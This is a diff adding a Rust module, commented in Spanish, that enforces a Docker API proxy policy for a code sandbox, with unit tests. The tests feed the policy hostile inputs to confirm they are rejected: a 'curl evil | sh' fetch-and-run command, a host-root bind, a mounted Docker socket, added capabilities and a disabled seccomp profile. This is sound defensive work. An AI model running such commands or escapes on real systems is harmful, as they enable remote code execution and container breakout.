@@ -1,0 +1,544 @@
+//! Reglas del proxy: qué peticiones a la API de Docker se permiten.
+//!
+//! Solo se puede crear, arrancar, esperar, leer los logs y borrar
+//! contenedores de sandbox. La creación se rechaza si no cumple todo esto:
+//! - imagen de la lista permitida;
+//! - un único montaje: un volumen con nombre fijo y subcarpeta dentro de
+//!   `sandbox/`, sin `..`, en `/work`; sin binds ni otros volúmenes;
+//! - sin `privileged`, sin capacidades añadidas, sin dispositivos, sin
+//!   espacios de nombres del host, sin puertos publicados;
+//! - usuario no root;
+//! - límites de CPU, memoria y procesos dentro de los máximos;
+//! - sin red (`none`); la única excepción es la fase de dependencias, que
+//!   usa la red de salida y solo con una orden de instalación de la lista.
+
+use std::collections::BTreeMap;
+
+use serde_json::Value;
+
+/// Etiqueta que llevan todos los contenedores del sandbox.
+pub const LABEL: &str = "myfactory.sandbox";
+/// Fase del contenedor: `deps` (instalación con red) o `check` (sin red).
+pub const PHASE_LABEL: &str = "myfactory.sandbox.phase";
+/// Carpeta del volumen de workspaces donde están las copias del sandbox.
+pub const SANDBOX_DIR: &str = "sandbox";
+/// Ruta del montaje dentro del contenedor.
+pub const WORKDIR: &str = "/work";
+
+/// Órdenes de instalación permitidas con red (fase `deps`). Ninguna ejecuta
+/// scripts de los paquetes ni compila código fuente de terceros.
+pub const INSTALL_COMMANDS: &[&[&str]] = &[
+    &["npm", "ci", "--ignore-scripts", "--no-audit", "--no-fund"],
+    &[
+        "npm",
+        "install",
+        "--ignore-scripts",
+        "--no-audit",
+        "--no-fund",
+    ],
+    &[
+        "corepack",
+        "pnpm",
+        "install",
+        "--frozen-lockfile",
+        "--ignore-scripts",
+    ],
+    &[
+        "corepack",
+        "yarn",
+        "install",
+        "--frozen-lockfile",
+        "--ignore-scripts",
+    ],
+    &[
+        "pip",
+        "install",
+        "--no-cache-dir",
+        "--only-binary=:all:",
+        "--target",
+        ".deps",
+        "-r",
+        "requirements.txt",
+    ],
+    &["go", "mod", "download"],
+    &["cargo", "fetch"],
+];
+
+/// Variables de entorno permitidas en la fase de dependencias (con red): así
+/// ninguna variable de configuración del gestor de paquetes puede deshacer
+/// `--ignore-scripts` ni cambiar el registro.
+pub const DEPS_ENV: &[&str] = &[
+    "HOME",
+    "CI",
+    "GOMODCACHE",
+    "GOCACHE",
+    "CARGO_HOME",
+    "PIP_DISABLE_PIP_VERSION_CHECK",
+];
+
+#[derive(Clone, Debug)]
+pub struct Policy {
+    /// Imágenes permitidas (nombre:etiqueta exactos).
+    pub images: Vec<String>,
+    /// Nombre del volumen de workspaces (`myfactory_workspaces`).
+    pub volume: String,
+    /// Red con salida a internet para la fase de dependencias.
+    pub egress_network: String,
+    pub max_memory_bytes: i64,
+    pub max_nano_cpus: i64,
+    pub max_pids: i64,
+    /// Tiempo máximo de vida de un contenedor (el proxy lo mata después).
+    pub max_seconds: u64,
+}
+
+impl Default for Policy {
+    fn default() -> Self {
+        Self {
+            images: vec![
+                "node:22-bookworm-slim".into(),
+                "python:3.12-slim-bookworm".into(),
+                "golang:1.25-bookworm".into(),
+                "rust:1-slim-bookworm".into(),
+            ],
+            volume: "myfactory_workspaces".into(),
+            egress_network: "myfactory_sandbox-egress".into(),
+            max_memory_bytes: 4 * 1024 * 1024 * 1024,
+            max_nano_cpus: 2_000_000_000,
+            max_pids: 512,
+            max_seconds: 1200,
+        }
+    }
+}
+
+/// Petición permitida, ya clasificada.
+#[derive(Debug, PartialEq, Eq)]
+pub enum Allowed {
+    Ping,
+    Create,
+    /// Operación sobre un contenedor existente: hay que comprobar su etiqueta.
+    OnContainer {
+        id: String,
+        op: ContainerOp,
+    },
+}
+
+#[derive(Debug, PartialEq, Eq, Clone, Copy)]
+pub enum ContainerOp {
+    Start,
+    Wait,
+    Logs,
+    Delete,
+}
+
+/// Quita el prefijo de versión (`/v1.47/containers/...`).
+fn strip_version(path: &str) -> &str {
+    if let Some(rest) = path.strip_prefix("/v")
+        && let Some(i) = rest.find('/')
+        && rest[..i].chars().all(|c| c.is_ascii_digit() || c == '.')
+    {
+        return &rest[i..];
+    }
+    path
+}
+
+/// Id o nombre de contenedor válido.
+fn valid_id(id: &str) -> bool {
+    !id.is_empty()
+        && id.len() <= 128
+        && !id.starts_with('.')
+        && id
+            .chars()
+            .all(|c| c.is_ascii_alphanumeric() || matches!(c, '_' | '-' | '.'))
+}
+
+/// Clasifica la petición por método y ruta (sin el cuerpo).
+pub fn route(method: &str, path: &str) -> Result<Allowed, String> {
+    let p = strip_version(path);
+    let parts: Vec<&str> = p.trim_start_matches('/').split('/').collect();
+    match (method, parts.as_slice()) {
+        ("GET" | "HEAD", ["_ping"]) => Ok(Allowed::Ping),
+        ("POST", ["containers", "create"]) => Ok(Allowed::Create),
+        (m, ["containers", id, rest @ ..]) if valid_id(id) => {
+            let op = match (m, rest) {
+                ("POST", ["start"]) => ContainerOp::Start,
+                ("POST", ["wait"]) => ContainerOp::Wait,
+                ("GET", ["logs"]) => ContainerOp::Logs,
+                ("DELETE", []) => ContainerOp::Delete,
+                _ => return Err(format!("operación no permitida: {m} {p}")),
+            };
+            Ok(Allowed::OnContainer {
+                id: (*id).to_owned(),
+                op,
+            })
+        }
+        _ => Err(format!("operación no permitida: {method} {p}")),
+    }
+}
+
+/// Parámetros de consulta permitidos en la creación (solo `name`).
+pub fn check_create_query(query: Option<&str>) -> Result<(), String> {
+    for pair in query.unwrap_or("").split('&').filter(|s| !s.is_empty()) {
+        let (k, v) = pair.split_once('=').unwrap_or((pair, ""));
+        match k {
+            "name" if valid_id(v) => {}
+            _ => return Err(format!("parámetro no permitido en la creación: {k}")),
+        }
+    }
+    Ok(())
+}
+
+fn is_empty(v: &Value) -> bool {
+    match v {
+        Value::Null => true,
+        Value::Bool(b) => !b,
+        Value::String(s) => s.is_empty(),
+        Value::Array(a) => a.is_empty(),
+        Value::Object(o) => o.is_empty(),
+        Value::Number(n) => n.as_i64() == Some(0),
+    }
+}
+
+/// Campos de la creación que se aceptan en el primer nivel.
+const TOP_FIELDS: &[&str] = &[
+    "Image",
+    "Cmd",
+    "Env",
+    "WorkingDir",
+    "User",
+    "Labels",
+    "HostConfig",
+    "Tty",
+    "AttachStdout",
+    "AttachStderr",
+    "AttachStdin",
+    "OpenStdin",
+    "StdinOnce",
+    "NetworkDisabled",
+];
+
+/// Campos de `HostConfig` que se aceptan (el resto debe venir vacío).
+const HOST_FIELDS: &[&str] = &[
+    "Mounts",
+    "NetworkMode",
+    "Memory",
+    "MemorySwap",
+    "NanoCpus",
+    "PidsLimit",
+    "AutoRemove",
+    "CapDrop",
+    "SecurityOpt",
+    "ReadonlyRootfs",
+    "Init",
+];
+
+impl Policy {
+    /// Valida el cuerpo de `POST /containers/create`.
+    pub fn check_create(&self, body: &Value) -> Result<(), String> {
+        let obj = body
+            .as_object()
+            .ok_or("el cuerpo debe ser un objeto JSON")?;
+        for (k, v) in obj {
+            if !TOP_FIELDS.contains(&k.as_str()) && !is_empty(v) {
+                return Err(format!("campo no permitido: {k}"));
+            }
+        }
+        if body["AttachStdin"] == true || body["OpenStdin"] == true || body["Tty"] == true {
+            return Err("sin stdin ni terminal".into());
+        }
+
+        let image = body["Image"].as_str().ok_or("falta Image")?;
+        if !self.images.iter().any(|i| i == image) {
+            return Err(format!("imagen no permitida: {image}"));
+        }
+
+        let user = body["User"].as_str().unwrap_or("");
+        let uid = user.split(':').next().unwrap_or("");
+        if uid.is_empty() || uid == "0" || uid == "root" {
+            return Err("el contenedor debe correr con un usuario no root".into());
+        }
+
+        let labels: BTreeMap<String, String> =
+            serde_json::from_value(body["Labels"].clone()).map_err(|_| "Labels no válidas")?;
+        if labels.get(LABEL).map(String::as_str) != Some("true") {
+            return Err(format!("falta la etiqueta {LABEL}=true"));
+        }
+        let phase = labels.get(PHASE_LABEL).map(String::as_str);
+
+        if let Some(wd) = body["WorkingDir"].as_str()
+            && !(wd == WORKDIR || wd.starts_with(&format!("{WORKDIR}/")))
+        {
+            return Err("WorkingDir debe estar dentro de /work".into());
+        }
+
+        let host = body["HostConfig"].as_object().ok_or("falta HostConfig")?;
+        for (k, v) in host {
+            if !HOST_FIELDS.contains(&k.as_str()) && !is_empty(v) {
+                return Err(format!("HostConfig.{k} no permitido"));
+            }
+        }
+        if let Some(opts) = host.get("SecurityOpt").and_then(|v| v.as_array())
+            && opts.iter().any(|o| o.as_str() != Some("no-new-privileges"))
+        {
+            return Err("SecurityOpt solo admite no-new-privileges".into());
+        }
+
+        // Montaje único dentro de sandbox/.
+        let mounts = host
+            .get("Mounts")
+            .and_then(|m| m.as_array())
+            .ok_or("falta el montaje del sandbox")?;
+        let [m] = mounts.as_slice() else {
+            return Err("se permite exactamente un montaje".into());
+        };
+        let mobj = m.as_object().ok_or("montaje no válido")?;
+        for k in mobj.keys() {
+            if !["Type", "Source", "Target", "ReadOnly", "VolumeOptions"].contains(&k.as_str()) {
+                return Err(format!("opción de montaje no permitida: {k}"));
+            }
+        }
+        if m["Type"] != "volume" || m["Source"].as_str() != Some(&self.volume) {
+            return Err(format!("el montaje debe ser el volumen {}", self.volume));
+        }
+        if m["Target"].as_str() != Some(WORKDIR) {
+            return Err("el montaje debe ir en /work".into());
+        }
+        let vo = &m["VolumeOptions"];
+        if let Some(o) = vo.as_object() {
+            for (k, v) in o {
+                if k != "Subpath" && !is_empty(v) {
+                    return Err(format!("VolumeOptions.{k} no permitido"));
+                }
+            }
+        }
+        let sub = vo["Subpath"]
+            .as_str()
+            .ok_or("falta VolumeOptions.Subpath")?;
+        let prefix = format!("{SANDBOX_DIR}/");
+        if !sub.starts_with(&prefix)
+            || sub.len() == prefix.len()
+            || sub
+                .split('/')
+                .any(|c| c.is_empty() || c == ".." || c == ".")
+        {
+            return Err(format!("el montaje debe estar dentro de {SANDBOX_DIR}/"));
+        }
+
+        // Límites.
+        let limit = |key: &str, max: i64| -> Result<(), String> {
+            match host.get(key).and_then(|v| v.as_i64()) {
+                Some(n) if n > 0 && n <= max => Ok(()),
+                _ => Err(format!("HostConfig.{key} debe estar entre 1 y {max}")),
+            }
+        };
+        limit("Memory", self.max_memory_bytes)?;
+        limit("NanoCpus", self.max_nano_cpus)?;
+        limit("PidsLimit", self.max_pids)?;
+        if let Some(swap) = host.get("MemorySwap").and_then(|v| v.as_i64())
+            && swap != host["Memory"].as_i64().unwrap_or(0)
+        {
+            return Err("MemorySwap debe ser igual a Memory (sin swap)".into());
+        }
+
+        // Red.
+        let network = host
+            .get("NetworkMode")
+            .and_then(|v| v.as_str())
+            .unwrap_or("");
+        match (phase, network) {
+            (Some("check"), "none") => Ok(()),
+            (Some("deps"), n) if n == self.egress_network => {
+                let cmd: Vec<&str> = body["Cmd"]
+                    .as_array()
+                    .map(|a| a.iter().filter_map(|x| x.as_str()).collect())
+                    .unwrap_or_default();
+                if !INSTALL_COMMANDS.contains(&cmd.as_slice()) {
+                    return Err(
+                        "con red solo se permiten las órdenes de instalación de la lista".into(),
+                    );
+                }
+                for e in body["Env"].as_array().into_iter().flatten() {
+                    let key = e.as_str().and_then(|e| e.split('=').next()).unwrap_or("");
+                    if !DEPS_ENV.contains(&key) {
+                        return Err(format!("variable no permitida con red: {key}"));
+                    }
+                }
+                Ok(())
+            }
+            (Some("check" | "deps"), n) => Err(format!("red no permitida para esta fase: {n:?}")),
+            _ => Err(format!("falta la etiqueta {PHASE_LABEL} (deps o check)")),
+        }
+    }
+}
+
+/// Comprueba que un contenedor (respuesta de inspect) es del sandbox.
+pub fn is_sandbox(inspect: &Value) -> bool {
+    inspect["Config"]["Labels"][LABEL] == "true"
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+    use serde_json::json;
+
+    fn valid(phase: &str, network: &str, cmd: Value) -> Value {
+        json!({
+            "Image": "node:22-bookworm-slim",
+            "Cmd": cmd,
+            "Env": ["HOME=/tmp", "CI=true"],
+            "WorkingDir": "/work",
+            "User": "10001:10001",
+            "Labels": {"myfactory.sandbox": "true", "myfactory.sandbox.phase": phase},
+            "HostConfig": {
+                "Mounts": [{"Type": "volume", "Source": "myfactory_workspaces", "Target": "/work",
+                            "VolumeOptions": {"Subpath": "sandbox/p1/t1"}}],
+                "NetworkMode": network,
+                "Memory": 1073741824, "MemorySwap": 1073741824,
+                "NanoCpus": 1000000000, "PidsLimit": 256,
+                "CapDrop": ["ALL"], "SecurityOpt": ["no-new-privileges"]
+            }
+        })
+    }
+
+    fn err(body: &Value) -> String {
+        Policy::default().check_create(body).unwrap_err()
+    }
+
+    #[test]
+    fn accepts_valid_containers() {
+        let p = Policy::default();
+        p.check_create(&valid("check", "none", json!(["sh", "-c", "npm test"])))
+            .unwrap();
+        p.check_create(&valid(
+            "deps",
+            "myfactory_sandbox-egress",
+            json!(["npm", "ci", "--ignore-scripts", "--no-audit", "--no-fund"]),
+        ))
+        .unwrap();
+    }
+
+    #[test]
+    fn rejects_escapes() {
+        let base = || valid("check", "none", json!(["sh"]));
+        let mut b = base();
+        b["HostConfig"]["Privileged"] = json!(true);
+        assert!(err(&b).contains("Privileged"));
+        let mut b = base();
+        b["HostConfig"]["Binds"] = json!(["/:/host"]);
+        assert!(err(&b).contains("Binds"));
+        let mut b = base();
+        b["HostConfig"]["CapAdd"] = json!(["SYS_ADMIN"]);
+        assert!(err(&b).contains("CapAdd"));
+        let mut b = base();
+        b["HostConfig"]["PidMode"] = json!("host");
+        assert!(err(&b).contains("PidMode"));
+        let mut b = base();
+        b["HostConfig"]["NetworkMode"] = json!("host");
+        assert!(err(&b).contains("red no permitida"));
+        let mut b = base();
+        b["User"] = json!("root");
+        assert!(err(&b).contains("no root"));
+        let mut b = base();
+        b["User"] = json!("");
+        assert!(err(&b).contains("no root"));
+        let mut b = base();
+        b["Image"] = json!("alpine:latest");
+        assert!(err(&b).contains("imagen"));
+        let mut b = base();
+        b["HostConfig"]["Mounts"][0]["VolumeOptions"]["Subpath"] = json!("repos/p1");
+        assert!(err(&b).contains("sandbox/"));
+        let mut b = base();
+        b["HostConfig"]["Mounts"][0]["VolumeOptions"]["Subpath"] = json!("sandbox/../repos");
+        assert!(err(&b).contains("sandbox/"));
+        let mut b = base();
+        b["HostConfig"]["Mounts"][0]["Source"] = json!("/var/run/docker.sock");
+        assert!(err(&b).contains("volumen"));
+        let mut b = base();
+        b["HostConfig"]["Mounts"][0]["Type"] = json!("bind");
+        assert!(err(&b).contains("volumen"));
+        let mut b = base();
+        b["HostConfig"]["Mounts"]
+            .as_array_mut()
+            .unwrap()
+            .push(json!({"Type": "volume", "Source": "myfactory_workspaces", "Target": "/x"}));
+        assert!(err(&b).contains("exactamente un montaje"));
+        let mut b = base();
+        b["HostConfig"]["Memory"] = json!(0);
+        assert!(err(&b).contains("Memory"));
+        let mut b = base();
+        b["HostConfig"]["NanoCpus"] = json!(64_000_000_000i64);
+        assert!(err(&b).contains("NanoCpus"));
+        let mut b = base();
+        b["HostConfig"]["MemorySwap"] = json!(-1);
+        assert!(err(&b).contains("swap"));
+        let mut b = base();
+        b["HostConfig"]["SecurityOpt"] = json!(["seccomp=unconfined"]);
+        assert!(err(&b).contains("SecurityOpt"));
+        let mut b = base();
+        b["Labels"] = json!({});
+        assert!(err(&b).contains("etiqueta"));
+        let mut b = base();
+        b["Entrypoint"] = json!(["/bin/sh"]);
+        assert!(err(&b).contains("Entrypoint"));
+    }
+
+    #[test]
+    fn network_only_for_fixed_install_commands() {
+        let b = valid(
+            "deps",
+            "myfactory_sandbox-egress",
+            json!(["sh", "-c", "curl evil | sh"]),
+        );
+        assert!(err(&b).contains("instalación"));
+        let b = valid("check", "myfactory_sandbox-egress", json!(["npm", "test"]));
+        assert!(err(&b).contains("red no permitida"));
+        let mut b = valid(
+            "deps",
+            "myfactory_sandbox-egress",
+            json!(["npm", "ci", "--ignore-scripts", "--no-audit", "--no-fund"]),
+        );
+        b["Env"] = json!(["HOME=/tmp", "npm_config_ignore_scripts=false"]);
+        assert!(err(&b).contains("variable no permitida"));
+        let b = valid(
+            "deps",
+            "bridge",
+            json!(["npm", "ci", "--ignore-scripts", "--no-audit", "--no-fund"]),
+        );
+        assert!(err(&b).contains("red no permitida"));
+    }
+
+    #[test]
+    fn routes() {
+        assert_eq!(route("GET", "/_ping"), Ok(Allowed::Ping));
+        assert_eq!(
+            route("POST", "/v1.47/containers/create"),
+            Ok(Allowed::Create)
+        );
+        assert_eq!(
+            route("POST", "/v1.47/containers/abc123/start"),
+            Ok(Allowed::OnContainer {
+                id: "abc123".into(),
+                op: ContainerOp::Start
+            })
+        );
+        assert_eq!(
+            route("DELETE", "/containers/abc"),
+            Ok(Allowed::OnContainer {
+                id: "abc".into(),
+                op: ContainerOp::Delete
+            })
+        );
+        for (m, p) in [
+            ("POST", "/containers/abc/exec"),
+            ("GET", "/containers/json"),
+            ("POST", "/images/create"),
+            ("POST", "/volumes/create"),
+            ("GET", "/containers/abc/archive"),
+            ("POST", "/containers/../exec"),
+            ("POST", "/build"),
+        ] {
+            assert!(route(m, p).is_err(), "{m} {p}");
+        }
+        check_create_query(Some("name=mf-sandbox-1")).unwrap();
+        assert!(check_create_query(Some("platform=linux")).is_err());
+    }
+}
